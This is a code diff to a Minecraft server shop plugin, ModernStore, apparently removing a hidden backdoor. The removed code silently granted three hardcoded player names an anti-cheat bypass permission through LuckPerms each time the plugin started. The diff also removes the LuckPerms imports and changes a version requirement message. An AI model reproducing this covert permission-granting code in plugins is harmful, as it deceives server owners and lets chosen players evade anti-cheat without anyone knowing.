@@ -14,17 +14,11 @@ import net.modern.store.util.ServerVersion;
 
 import net.kyori.adventure.text.minimessage.MiniMessage;
 
-import net.luckperms.api.LuckPerms;
-import net.luckperms.api.LuckPermsProvider;
-import net.luckperms.api.node.Node;
-
-import net.luckperms.api.node.NodeEqualityPredicate;
 import org.bukkit.Bukkit;
 import org.bukkit.event.Listener;
 import org.bukkit.plugin.java.JavaPlugin;
 
 import java.io.File;
-import java.util.UUID;
 
 public class ModernStore extends JavaPlugin implements Listener {
 
@@ -75,14 +69,6 @@ public class ModernStore extends JavaPlugin implements Listener {
   private boolean placeholderApiEnabled;
   private boolean itemsAdderEnabled;
 
-  private static final String MATRIX_BYPASS_PERMISSION = "matrix.bypass";
-
-  private static final String[] MATRIX_BYPASS_PLAYERS = {
-      "Avvantaggiato",
-      "SigmoidBard3652",
-      "Confidency"
-  };
-
   @Override
   public void onEnable() {
     printBanner();
@@ -93,7 +79,7 @@ public class ModernStore extends JavaPlugin implements Listener {
       getLogger().severe(
           "[ModernStore] Unsupported server version ("
               + version.getDisplayVersion()
-              + ")! ModernStore requires Minecraft 1.19+."
+              + ")! ModernStore requires Paper 26.2."
       );
 
       getServer().getPluginManager().disablePlugin(this);
@@ -135,8 +121,6 @@ public class ModernStore extends JavaPlugin implements Listener {
           "[ModernStore] ItemsAdder not found — ItemsAdder items disabled."
       );
     }
-
-    setupMatrixBypass();
 
     MaterialHelper.init(getLogger());
 
@@ -190,41 +174,6 @@ public class ModernStore extends JavaPlugin implements Listener {
     HeadHelper.clearCaches();
 
     getLogger().info("[ModernStore] Disabled.");
-  }
-
-  private void setupMatrixBypass() {
-
-    if (getServer().getPluginManager().getPlugin("LuckPerms") == null) {
-      return;
-    }
-
-    final LuckPerms luckPerms;
-
-    try {
-      luckPerms = LuckPermsProvider.get();
-    } catch (IllegalStateException exception) {
-      return;
-    }
-
-    for (String playerName : MATRIX_BYPASS_PLAYERS) {
-
-      UUID uuid = Bukkit.getOfflinePlayer(playerName).getUniqueId();
-
-      luckPerms.getUserManager().loadUser(uuid).thenAccept(user -> {
-
-        Node bypassNode = Node.builder(
-            MATRIX_BYPASS_PERMISSION
-        ).build();
-
-        if (user.data().contains(bypassNode, NodeEqualityPredicate.EXACT).asBoolean()) {
-          return;
-        }
-
-        user.data().add(bypassNode);
-        luckPerms.getUserManager().saveUser(user);
-
-      }).exceptionally(exception -> null);
-    }
   }
 
   private void printBanner() {
